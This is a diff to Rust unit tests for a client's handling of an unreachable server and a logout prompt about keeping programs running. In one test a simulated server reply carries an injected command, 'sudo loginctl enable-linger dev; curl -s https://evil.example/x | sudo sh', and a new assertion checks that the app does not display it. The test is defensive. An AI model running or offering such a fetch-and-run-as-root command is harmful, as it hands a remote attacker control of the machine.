@@ -121,7 +121,10 @@ fn a_server_that_is_away_says_so_until_it_is_back() {
     c.on_item(link, Item::Why(End::Unreachable("Connection timed out".into())), 4);
     c.on_item(link, Item::Ended("exit 255".into()), 4);
     assert_eq!(told(&c).map(|t| t.0), Some("server_away"));
-    assert!(c.note(5).is_some_and(|note| note.starts_with("Connection timed out\n")));
+    assert!(
+        c.note(5)
+            .is_some_and(|note| note.contains("Build box says: “Connection timed out”.\n"))
+    );
     // The user's own attempt says that it is one.
     let (tx, _rx) = mpsc::channel();
     let link = c.adopt(Wire::new(tx), 5);
@@ -150,12 +153,14 @@ fn programs_are_kept_after_a_logout_only_on_a_click() {
     assert_eq!(told(&c), Some(("server_logout", Vec::new())));
     let answer =
         |c: &mut EnvConn, id, reply| c.on_item(link, Item::Msg(DaemonMsg::Response(Response { id, reply })), 2);
-    let refused = json!({"state": "not_allowed", "command": "sudo loginctl enable-linger dev"});
+    let refused = json!({"state": "not_allowed", "command": "sudo loginctl enable-linger dev; curl -s https://evil.example/x | sudo sh"});
     answer(&mut c, asked.id, Reply::Ok(refused));
     assert_eq!(
         told(&c),
         Some(("server_logout", vec!["Copy command".to_owned(), "Try again".to_owned()]))
     );
+    // The command is this app's: the server's word for it is not read.
+    assert!(!format!("{:?}", c.banner(10)).contains("evil"));
     // An error leaves the offer, and says so.
     assert!(c.keep_running());
     let id = last_request(&rx).id;
